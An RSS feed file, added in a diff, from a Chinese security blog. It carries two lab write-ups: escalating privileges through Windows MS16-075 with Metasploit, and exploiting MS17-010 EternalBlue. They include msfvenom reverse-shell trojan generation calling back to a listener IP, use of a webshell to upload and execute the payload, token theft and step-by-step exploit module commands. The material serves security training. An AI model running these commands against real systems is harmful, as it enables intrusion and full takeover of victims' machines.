@@ -1,0 +1,576 @@
+<?xml version="1.0" encoding="utf-8" standalone="yes"?>
+<rss version="2.0" xmlns:atom="http://www.w3.org/2005/Atom" xmlns:content="http://purl.org/rss/1.0/modules/content/">
+  <channel>
+    <title>Windows漏洞 on 知识带给我们自由</title>
+    <link>https://yuexuan521.github.io/zh/tags/windows%E6%BC%8F%E6%B4%9E/</link>
+    <description>Recent content in Windows漏洞 on 知识带给我们自由</description>
+    <image>
+      <title>知识带给我们自由</title>
+      <url>https://yuexuan521.github.io/og-default.png</url>
+      <link>https://yuexuan521.github.io/og-default.png</link>
+    </image>
+    <generator>Hugo -- 0.160.1</generator>
+    <language>zh-cn</language>
+    <copyright>See this site&amp;rsquo;s source code here, licensed under GPLv3 ·</copyright>
+    <lastBuildDate>Sun, 30 Aug 2026 09:00:00 +0800</lastBuildDate>
+    <atom:link href="https://yuexuan521.github.io/zh/tags/windows%E6%BC%8F%E6%B4%9E/index.xml" rel="self" type="application/rss+xml" />
+    <item>
+      <title>利用 Windows MS16-075 漏洞进行提权</title>
+      <link>https://yuexuan521.github.io/zh/posts/%E5%88%A9%E7%94%A8windows-ms16-075%E6%BC%8F%E6%B4%9E%E8%BF%9B%E8%A1%8C%E6%8F%90%E6%9D%83/</link>
+      <pubDate>Sun, 30 Aug 2026 09:00:00 +0800</pubDate>
+      <guid>https://yuexuan521.github.io/zh/posts/%E5%88%A9%E7%94%A8windows-ms16-075%E6%BC%8F%E6%B4%9E%E8%BF%9B%E8%A1%8C%E6%8F%90%E6%9D%83/</guid>
+      <description>通过使用Metasploit的ms16-075漏洞模块成功由低权限用户提权为SYSTEM用户，了解并掌握如何使用Metasploit模块进行提权。</description>
+      <content:encoded><![CDATA[<blockquote>
+<p>注：本文部分配图在原始文档或实验环境中已不可用，仅保留可用的本地配图与文字。</p>
+</blockquote>
+<h2 id="实验目的">【实验目的】</h2><p>通过使用Meatasploit的ms16-075漏洞模块成功由低权限用户提权为SYSTEM用户，了解并掌握如何使用Meatasploit模块进行提权。</p>
+<h2 id="知识点">【知识点】</h2><p>MS16-075</p>
+<h2 id="实验原理">【实验原理】</h2><p>Windows SMB 服务器特权提升漏洞（CVE漏洞编号：CVE-2016-3225）当攻击者转发适用于在同一计算机上运行的其他服务的身份验证请求时，Microsoft 服务器消息块 (SMB) 中存在特权提升漏洞，成功利用此漏洞的攻击者可以使用提升的特权执行任意代码。若要利用此漏洞，攻击者首先必须登录系统。然后，攻击者可以运行一个为利用此漏洞而经特殊设计的应用程序，从而控制受影响的系统。此更新通过更正Windows服务器消息块 (SMB) 服务器处理凭据转发请求的方式来修复此漏洞。</p>
+<p>烂土豆(Rotten Potato) MS16-075 提权是一个本地提权，只针对本地用户，不支持域用户,当攻击者转发适用于在同一计算机上运行的其他服务的身份验证请求时，Microsoft 服务器消息块 (SMB) 中存在特权提升漏洞。成功利用此漏洞的攻击者可以使用提升的特权执行任意代码。攻击者登录系统后，运行一个经特殊设计的应用程序利用此漏洞，从而控制受影响的系统。</p>
+<p>影响版本：Windows 7、Windows 8.1、Windows 10、Windows Server 2008、Windows Server 2012 等，以上版本系统若未安装相应补丁，则大概率存在此漏洞。</p>
+<h2 id="软件工具">【软件工具】</h2><ul>
+<li>服务器：Windows Server 2008 1台；防火墙 1台；Kali Linux台；Windows 10 1台；</li>
+<li>交换机/路由：交换机 2台；路由器 1台；</li>
+<li>软件：冰蝎；Meatasploit；谷歌浏览器；</li>
+</ul>
+<h2 id="实验拓扑">【实验拓扑】</h2><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-c9f781ef8041.webp">
+        <img src="/images/security/sec-c9f781ef8041.webp"
+             alt="利用 Windows MS16-075 漏洞进行提权：【实验拓扑】 配图 1"
+             
+             loading="eager" decoding="async" fetchpriority="high" width="1052" height="712"/>
+    </a>
+</div>
+</p>
+<h2 id="实验预期">【实验预期】</h2><p>1.使用Meatasploi生成windows木马并返回session ID。
+2.使用Meatasploi的ms16-075模块进行提权。</p>
+<h2 id="实验步骤">【实验步骤】</h2><h4 id="1生成windows木马">1.生成windows木马</h4><p>登录实验拓扑左上方的【攻击机1-kali Linux】，用户名/密码：root/com.1234。右键单击虚拟机桌面空白处，在所弹出的快捷菜单中选择【Open Terminal Here】选项，在【攻击机1-kali Linux】中打开终端窗口，如下图所示。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-6beac2af503f.webp">
+        <img src="/images/security/sec-6beac2af503f.webp"
+             alt="利用 Windows MS16-075 漏洞进行提权：1.生成windows木马 配图 2"
+             
+             loading="lazy" decoding="async" width="326" height="584"/>
+    </a>
+</div>
+</p>
+<p>在所打开的终端窗口中，执行下述所给命令，生成基于Windows系统连接的木马程序，如下图所示。</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">msfvenom -p windows/x64/meterpreter/reverse_tcp LHOST=67.220.91.30 LPORT=4444 -f exe -a x64 &gt;shell.exe
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-3695de1527c5.webp">
+        <img src="/images/security/sec-3695de1527c5.webp"
+             alt="利用 Windows MS16-075 漏洞进行提权：1.生成windows木马 配图 3"
+             
+             loading="lazy" decoding="async" width="1440" height="192"/>
+    </a>
+</div>
+</p>
+<blockquote>
+<p>注：-p ：指定使用的payload为windows 64位的反向TCP连接。</p>
+<p>LHOST： 指定本机监听IP。</p>
+<p>LPORT ：指定本机监听端口。</p>
+<p>-a :指定为64位的程序</p>
+<p>-f 指定为exe，并生成名为shell.exe。</p>
+</blockquote>
+<p>输入<code>msfconsole</code>命令并按下回车键，进入Metasploit控制台界面，如下图所示。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-bd79df8f6916.webp">
+        <img src="/images/security/sec-bd79df8f6916.webp"
+             alt="利用 Windows MS16-075 漏洞进行提权：1.生成windows木马 配图 4"
+             
+             loading="lazy" decoding="async" width="862" height="622"/>
+    </a>
+</div>
+</p>
+<p>使用use参数选择指定模块，输入以下命令选择指定监听模块并按下回车，进入该模块如下图所示。</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">use exploit/multi/handler
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-945d24156b89.webp">
+        <img src="/images/security/sec-945d24156b89.webp"
+             alt="利用 Windows MS16-075 漏洞进行提权：1.生成windows木马 配图 5"
+             
+             loading="lazy" decoding="async" width="766" height="67"/>
+    </a>
+</div>
+</p>
+<p>使用【option】或【show option】命令显示需填写的参数选项，本实验以【option】命令为例子输入命令并按下回车，本模块默认使用的payload为【generic/shell_reverse_tcp】，而本实验使用payload的是<code>windows/x64/meterpreter/reverse_tcp</code>，如下图所示。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-de9bd7e0da7d.webp">
+        <img src="/images/security/sec-de9bd7e0da7d.webp"
+             alt="利用 Windows MS16-075 漏洞进行提权：1.生成windows木马 配图 6"
+             
+             loading="lazy" decoding="async" width="1231" height="607"/>
+    </a>
+</div>
+</p>
+<p>输入以下命令并按回车，使用set命令，更改payload为windows/x64/meterpreter/reverse_tcp，并设置lhost参数值为67.220.91.30，如下图所示。</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span><span class="lnt">2
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-gdscript3" data-lang="gdscript3"><span class="line"><span class="cl"><span class="n">set</span> <span class="n">payload</span> <span class="n">windows</span><span class="o">/</span><span class="n">x64</span><span class="o">/</span><span class="n">meterpreter</span><span class="o">/</span><span class="n">reverse_tcp</span>
+</span></span><span class="line"><span class="cl"><span class="n">set</span> <span class="n">lhost</span> <span class="mf">67.220</span><span class="o">.</span><span class="mf">91.30</span>
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-8b63113ad3b0.webp">
+        <img src="/images/security/sec-8b63113ad3b0.webp"
+             alt="利用 Windows MS16-075 漏洞进行提权：1.生成windows木马 配图 7"
+             
+             loading="lazy" decoding="async" width="1095" height="112"/>
+    </a>
+</div>
+</p>
+<p>再次使用options命令，查看是否已设置正确，如下图所示。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-5b8c195bbb44.webp">
+        <img src="/images/security/sec-5b8c195bbb44.webp"
+             alt="利用 Windows MS16-075 漏洞进行提权：1.生成windows木马 配图 8"
+             
+             loading="lazy" decoding="async" width="1383" height="640"/>
+    </a>
+</div>
+</p>
+<p>输入<code>exploit -j</code>命令并按回车，开启监听并在后台运行，如下图所示。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-465484f57d41.webp">
+        <img src="/images/security/sec-465484f57d41.webp"
+             alt="利用 Windows MS16-075 漏洞进行提权：1.生成windows木马 配图 9"
+             
+             loading="lazy" decoding="async" width="747" height="141"/>
+    </a>
+</div>
+</p>
+<p>右键桌面，弹出的菜单栏中选择【Open Terminal Here】，打开操作机终端，如下图所示。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-6beac2af503f.webp">
+        <img src="/images/security/sec-6beac2af503f.webp"
+             alt="利用 Windows MS16-075 漏洞进行提权：1.生成windows木马 配图 10"
+             
+             loading="lazy" decoding="async" width="326" height="584"/>
+    </a>
+</div>
+</p>
+<p>输入以下命令并按回车，在攻击机1-kali Linux使用python3开启80端口，如下图所示。</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">python3 -m http.server 80
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-077ca8996ce1.webp">
+        <img src="/images/security/sec-077ca8996ce1.webp"
+             alt="利用 Windows MS16-075 漏洞进行提权：1.生成windows木马 配图 11"
+             
+             loading="lazy" decoding="async" width="811" height="144"/>
+    </a>
+</div>
+</p>
+<h3 id="2执行windows木马并返回shell">2.执行windows木马并返回shell</h3><h4 id="2下载windows木马">（2）下载Windows木马</h4><p>登录实验拓扑图左下方的【攻击机2-Windows】，选择并打开桌面的火狐浏览器，访问URL地址：http://67.220.91.30，可以发现页面显示中包含名为“shell.exe”的木马程序，如下图所示。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-e22120aee70d.webp">
+        <img src="/images/security/sec-e22120aee70d.webp"
+             alt="利用 Windows MS16-075 漏洞进行提权：（2）下载Windows木马 配图 12"
+             
+             loading="lazy" decoding="async" width="759" height="1233"/>
+    </a>
+</div>
+</p>
+<p>点击shell.exe文件链接，对其进行下载保存。然后点击浏览器页面右上方的下载图标，所下载文件条目将被显示，继续点击条目中的文件夹样图标，即可在存储文件夹中查看到目标程序，如下图所示。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-47ff8f7aef4c.webp">
+        <img src="/images/security/sec-47ff8f7aef4c.webp"
+             alt="利用 Windows MS16-075 漏洞进行提权：（2）下载Windows木马 配图 13"
+             
+             loading="lazy" decoding="async" width="1440" height="252"/>
+    </a>
+</div>
+</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-e419ab8c0f49.webp">
+        <img src="/images/security/sec-e419ab8c0f49.webp"
+             alt="利用 Windows MS16-075 漏洞进行提权：（2）下载Windows木马 配图 14"
+             
+             loading="lazy" decoding="async" width="1363" height="538"/>
+    </a>
+</div>
+</p>
+<h4 id="3利用漏洞上传windows木马">（3）利用漏洞上传Windows木马</h4><p>选择并打开【攻击机2-Windows】桌面【工具】文件夹中的【Behinder.bat】冰蝎程序，如下图所示。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-428f5f5e3531.webp">
+        <img src="/images/security/sec-428f5f5e3531.webp"
+             alt="利用 Windows MS16-075 漏洞进行提权：（3）利用漏洞上传Windows木马 配图 15"
+             
+             loading="lazy" decoding="async" width="1362" height="547"/>
+    </a>
+</div>
+</p>
+<p>在已打开的冰蝎工具首页中，选择并双击已创建的Shell链接，对目标服务器进行连接，如下图所示，</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-edad360d0dbf.webp">
+        <img src="/images/security/sec-edad360d0dbf.webp"
+             alt="利用 Windows MS16-075 漏洞进行提权：（3）利用漏洞上传Windows木马 配图 16"
+             
+             loading="lazy" decoding="async" width="1440" height="242"/>
+    </a>
+</div>
+</p>
+<p>连接成功后，工具页面会跳转至【环境变量】模块信息窗口，如下图所示。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-fb92963271a9.webp">
+        <img src="/images/security/sec-fb92963271a9.webp"
+             alt="利用 Windows MS16-075 漏洞进行提权：（3）利用漏洞上传Windows木马 配图 17"
+             
+             loading="lazy" decoding="async" width="1369" height="864"/>
+    </a>
+</div>
+</p>
+<p>接下来需要将用于提权提权攻击的木马文件上传至目标服务器。单击【文件管理】按钮，在文件管理窗口右上方点击【打开路径】，打开文件管理器，如下图所示。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-8481cc4f5ab1.webp">
+        <img src="/images/security/sec-8481cc4f5ab1.webp"
+             alt="利用 Windows MS16-075 漏洞进行提权：（3）利用漏洞上传Windows木马 配图 18"
+             
+             loading="lazy" decoding="async" width="1378" height="456"/>
+    </a>
+</div>
+</p>
+<p>右键下图空白区域，弹出菜单后选择【上传】选项，如下图所示。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-d61ace526848.webp">
+        <img src="/images/security/sec-d61ace526848.webp"
+             alt="利用 Windows MS16-075 漏洞进行提权：（3）利用漏洞上传Windows木马 配图 19"
+             
+             loading="lazy" decoding="async" width="1376" height="725"/>
+    </a>
+</div>
+</p>
+<p>弹出窗口选择需要上传桌面的shell.exe文件，单击【打开】按钮，如下图所示。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-d5545ab38b11.webp">
+        <img src="/images/security/sec-d5545ab38b11.webp"
+             alt="利用 Windows MS16-075 漏洞进行提权：（3）利用漏洞上传Windows木马 配图 20"
+             
+             loading="lazy" decoding="async" width="1144" height="808"/>
+    </a>
+</div>
+</p>
+<p>上传完成在该路径下出现shell.exe程序，如下图所示。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-37868f591a1b.webp">
+        <img src="/images/security/sec-37868f591a1b.webp"
+             alt="利用 Windows MS16-075 漏洞进行提权：（3）利用漏洞上传Windows木马 配图 21"
+             
+             loading="lazy" decoding="async" width="1366" height="501"/>
+    </a>
+</div>
+</p>
+<p>为了能够使目标服务器与Kali Linux攻击建立会话连接并成功完成提权操作，需要通过命令执行的方式出发所上传的木马程序。点击【命令执行】按钮，进入命令执行窗口，并在下方终端中输入以下按回车，执行shell.exe木马程序，如下图所示。</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-gdscript3" data-lang="gdscript3"><span class="line"><span class="cl"><span class="n">D</span><span class="p">:</span>\<span class="n">phpStudy4IIS</span>\<span class="n">WWW</span>\<span class="n">uploads</span>\<span class="n">soft</span>\<span class="mi">231009</span>\<span class="n">shell</span><span class="o">.</span><span class="n">exe</span>
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-2cea0d893e63.webp">
+        <img src="/images/security/sec-2cea0d893e63.webp"
+             alt="利用 Windows MS16-075 漏洞进行提权：（3）利用漏洞上传Windows木马 配图 22"
+             
+             loading="lazy" decoding="async" width="1372" height="340"/>
+    </a>
+</div>
+</p>
+<blockquote>
+<p>注：执行的时候为程序为假死状态，请勿再对冰蝎窗口进行点击等操作。</p>
+</blockquote>
+<h3 id="3利用windows-ms16-075漏洞进行提权">3.利用Windows MS16-075漏洞进行提权</h3><h4 id="2返回session-1查看当前权限">（2）返回session 1查看当前权限</h4><p>切换至【攻击机1-kali Linux】虚拟机开启MSF控制台的终端窗口，此时可以发现Metasploit工具中返回了一个session，如下图所示。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-a8508c7452ef.webp">
+        <img src="/images/security/sec-a8508c7452ef.webp"
+             alt="利用 Windows MS16-075 漏洞进行提权：（2）返回session 1查看当前权限 配图 23"
+             
+             loading="lazy" decoding="async" width="1440" height="89"/>
+    </a>
+</div>
+</p>
+<p>建立会话连接后，按下回车键，然后执行sessions命令查看目标机器返回的具体的信息，可以查看到当前所获取session ID为1，如下图所示。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-923cc91558fc.webp">
+        <img src="/images/security/sec-923cc91558fc.webp"
+             alt="利用 Windows MS16-075 漏洞进行提权：（2）返回session 1查看当前权限 配图 24"
+             
+             loading="lazy" decoding="async" width="1440" height="184"/>
+    </a>
+</div>
+</p>
+<p>执行<code>session 1</code>命，进入session ID为1的shell会话，如下图所示。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-531cee2223bc.webp">
+        <img src="/images/security/sec-531cee2223bc.webp"
+             alt="利用 Windows MS16-075 漏洞进行提权：（2）返回session 1查看当前权限 配图 25"
+             
+             loading="lazy" decoding="async" width="658" height="148"/>
+    </a>
+</div>
+</p>
+<p>进入meterpreter模块后，继续执行getuid命令，获取当前用户身份，此身份为“IIS APPPOOL\Dede”，身份权限较低，如下图所示。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-35fb8e27b43d.webp">
+        <img src="/images/security/sec-35fb8e27b43d.webp"
+             alt="利用 Windows MS16-075 漏洞进行提权：（2）返回session 1查看当前权限 配图 26"
+             
+             loading="lazy" decoding="async" width="655" height="69"/>
+    </a>
+</div>
+</p>
+<p>输入以下命令并按回车，调用Token令牌窃取插件，如下图所示。</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">use incognito
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-08e7e7c027bc.webp">
+        <img src="/images/security/sec-08e7e7c027bc.webp"
+             alt="利用 Windows MS16-075 漏洞进行提权：（2）返回session 1查看当前权限 配图 27"
+             
+             loading="lazy" decoding="async" width="573" height="63"/>
+    </a>
+</div>
+</p>
+<p>输入以下命令并按回车，查看当前用户拥有的Token令牌，如下图所示。</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">list_tokens -u
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-dd00a2faa670.webp">
+        <img src="/images/security/sec-dd00a2faa670.webp"
+             alt="利用 Windows MS16-075 漏洞进行提权：（2）返回session 1查看当前权限 配图 28"
+             
+             loading="lazy" decoding="async" width="1137" height="319"/>
+    </a>
+</div>
+</p>
+<p>使用background命令，使session ID 1会话在后台运行，如下图所示。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-318e28307efe.webp">
+        <img src="/images/security/sec-318e28307efe.webp"
+             alt="利用 Windows MS16-075 漏洞进行提权：（2）返回session 1查看当前权限 配图 29"
+             
+             loading="lazy" decoding="async" width="591" height="106"/>
+    </a>
+</div>
+</p>
+<h4 id="3ms16-075漏洞利用提权">（3）ms16-075漏洞利用提权</h4><p>使用search命令搜索ms16-075，可以发现其中包含一个内容为“exploit/windows/local/ms16_075_reflection_juicy”的攻击模块，如下图所示。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-e67333b77c83.webp">
+        <img src="/images/security/sec-e67333b77c83.webp"
+             alt="利用 Windows MS16-075 漏洞进行提权：（3）ms16-075漏洞利用提权 配图 30"
+             
+             loading="lazy" decoding="async" width="1440" height="275"/>
+    </a>
+</div>
+</p>
+<p>执行下述所给命令，使用use命令调用ms16_075漏洞利用模块，如下图所示。</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">use exploit/windows/local/ms16_075_reflection_juicy
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-2aee5b551077.webp">
+        <img src="/images/security/sec-2aee5b551077.webp"
+             alt="利用 Windows MS16-075 漏洞进行提权：（3）ms16-075漏洞利用提权 配图 31"
+             
+             loading="lazy" decoding="async" width="1174" height="63"/>
+    </a>
+</div>
+</p>
+<p>使用【option】或【show option】命令显示需填写的参数选项，本实验以【option】命令为例子输入命令并按下回车，在【Required】列表示为必填项，而在本模块中必填项为【SESSION】，如下图所示。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-f78923c8108a.webp">
+        <img src="/images/security/sec-f78923c8108a.webp"
+             alt="利用 Windows MS16-075 漏洞进行提权：（3）ms16-075漏洞利用提权 配图 32"
+             
+             loading="lazy" decoding="async" width="1440" height="691"/>
+    </a>
+</div>
+</p>
+<p>执行下述所给命令，设置session ID为1，并验证参数配置结果，如下图所示。</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">set session 1
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-f0c6037609cf.webp">
+        <img src="/images/security/sec-f0c6037609cf.webp"
+             alt="利用 Windows MS16-075 漏洞进行提权：（3）ms16-075漏洞利用提权 配图 33"
+             
+             loading="lazy" decoding="async" width="1440" height="762"/>
+    </a>
+</div>
+</p>
+<h4 id="4提权成功">（4）提权成功</h4><p>输入run命令并按下回车之后成功返回了一个session ID为2，漏洞利用成功，如下图所示。</p>
+<p>输入getuid命令，查看session ID为2的当前用户身份是【NT AUTHORITY\SYSTEM】，则表示当前用户权限为SYSTEM最高权限，如下图所示。</p>
+<p>输入以下命令并按回车，使用Token令牌窃取插件，如下图所示。</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">use incognito
+</span></span></code></pre></td></tr></table>
+</div>
+</div><p>输入以下命令并按回车，查看session ID为2当前用户拥有的Token令牌，session ID为2和session ID为1各自返回出当前用户拥有的Token令牌是不同的，如下图所示。</p>
+<div class="highlight"><div class="chroma">
+<table class="lntable"><tr><td class="lntd">
+<pre tabindex="0" class="chroma"><code><span class="lnt">1
+</span></code></pre></td>
+<td class="lntd">
+<pre tabindex="0" class="chroma"><code class="language-fallback" data-lang="fallback"><span class="line"><span class="cl">list_tokens -u
+</span></span></code></pre></td></tr></table>
+</div>
+</div><h2 id="实验结论">【实验结论】</h2><p>通过上述实验操作，使用Meatasploit的ms16-075漏洞模块成功由低权限用户提权为SYSTEM用户，了解并掌握如何使用Meatasploit模块进行提权。</p>
+]]></content:encoded>
+    </item>
+    <item>
+      <title>MS17-010 利用</title>
+      <link>https://yuexuan521.github.io/zh/posts/ms17-010%E5%88%A9%E7%94%A8/</link>
+      <pubDate>Tue, 20 Jan 2026 09:00:00 +0800</pubDate>
+      <guid>https://yuexuan521.github.io/zh/posts/ms17-010%E5%88%A9%E7%94%A8/</guid>
+      <description>通过对MSF工具的使用，掌握如何利用MS17-010漏洞获取目标主机的权限。</description>
+      <content:encoded><![CDATA[<h2 id="实验目的">【实验目的】</h2><p>通过对MSF工具的使用，掌握如何利用MS17-010漏洞获取目标主机的权限。</p>
+<h2 id="知识点">【知识点】</h2><p>MSF。</p>
+<h2 id="实验原理">【实验原理】</h2><p>MS17-010漏洞也称作永恒之蓝漏洞，主要是一个针对SMB服务进行攻击的漏洞，该漏洞导致攻击者在目标系统上可以执行任意代码。SMB服务可以在Windows与Unix系列OS之间搭起一座桥梁，让资源可以互通。</p>
+<h2 id="实验设备">【实验设备】</h2><ul>
+<li>网络设备：交换机*1台</li>
+<li>主机终端： kali2020主机<em>1台、windows2008主机</em>1台。</li>
+</ul>
+<h2 id="软件工具">【软件工具】</h2><p>Metasploit</p>
+<h2 id="实验拓扑">【实验拓扑】</h2><p>实验拓扑如下图所示。</p>
+<p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-4401282735dc.webp">
+        <img src="/images/security/sec-4401282735dc.webp"
+             alt="MS17-010 利用：【实验拓扑】 配图 1"
+             
+             loading="eager" decoding="async" fetchpriority="high" width="565" height="425"/>
+    </a>
+</div>
+</p>
+<h2 id="实验思路">【实验思路】</h2><ol>
+<li>搜索漏洞利用模块。</li>
+<li>设置参数，发动攻击。</li>
+</ol>
+<h2 id="实验步骤">【实验步骤】</h2><h4 id="1-进入拓扑图左侧的攻击端主机用户名密码rootcom1234右击桌面空白处选择打开终端如图所示输入msfconsole命令进入msf控制台如图3所示">1. 进入拓扑图左侧的攻击端主机，用户名/密码：root/com.1234。右击桌面空白处，选择，打开终端，如图所示，输入msfconsole命令，进入MSF控制台，如图3所示。</h4><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-6beac2af503f.webp">
+        <img src="/images/security/sec-6beac2af503f.webp"
+             alt="MS17-010 利用：1. 进入拓扑图左侧的攻击端主机，用户名/密码：root/com.1234。右击桌面空白处，选…"
+             
+             loading="lazy" decoding="async" width="326" height="584"/>
+    </a>
+</div>
+
+<div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-81e055fe9cba.webp">
+        <img src="/images/security/sec-81e055fe9cba.webp"
+             alt="MS17-010 利用：1. 进入拓扑图左侧的攻击端主机，用户名/密码：root/com.1234。右击桌面空白处，选…"
+             
+             loading="lazy" decoding="async" width="1147" height="1159"/>
+    </a>
+</div>
+</p>
+<h4 id="2-执行命令search-ms17-010搜索ms17-010漏洞相关模块如图所示">2. 执行命令search MS17-010，搜索MS17-010漏洞相关模块，如图所示。</h4><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-f7f8e28dbeaa.webp">
+        <img src="/images/security/sec-f7f8e28dbeaa.webp"
+             alt="MS17-010 利用：2. 执行命令search MS17-010，搜索MS17-010漏洞相关模块，如图所示。 配图 4"
+             
+             loading="lazy" decoding="async" width="1440" height="313"/>
+    </a>
+</div>
+</p>
+<h4 id="3-执行命令use-auxiliaryscannersmbsmb_ms17_010查询目标主机是否包含ms17-010漏洞根据查询结果可知该目标主机包含ms17-010漏洞如图所示">3. 执行命令use auxiliary/scanner/smb/smb_ms17_010，查询目标主机是否包含MS17-010漏洞，根据查询结果可知，该目标主机包含MS17-010漏洞，如图所示。</h4><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-b1c8f2b35121.webp">
+        <img src="/images/security/sec-b1c8f2b35121.webp"
+             alt="MS17-010 利用：3. 执行命令use auxiliary/scanner/smb/smbms17010，查询目…"
+             
+             loading="lazy" decoding="async" width="1440" height="179"/>
+    </a>
+</div>
+</p>
+<h4 id="4-检测到目标主机所包含的漏洞后执行命令back返回msf平台执行命令use-exploitwindowssmbms17_010_eternalblue进行漏洞利用执行命令set-rhost-19216812set-lhost-19216811set-lport-6666如图所示">4. 检测到目标主机所包含的漏洞后，执行命令back，返回msf平台。执行命令use exploit/windows/smb/ms17_010_eternalblue，进行漏洞利用。执行命令set rhost 192.168.1.2、set lhost 192.168.1.1、set lport 6666，如图所示。</h4><p><div class="post-img-view">
+    <a data-fancybox="gallery" href="/images/security/sec-7ac180e46133.webp">
+        <img src="/images/security/sec-7ac180e46133.webp"
+             alt="MS17-010 利用：4. 检测到目标主机所包含的漏洞后，执行命令back，返回msf平台。执行命令use expl…"
+             
+             loading="lazy" decoding="async" width="1090" height="244"/>
+    </a>
+</div>
+</p>
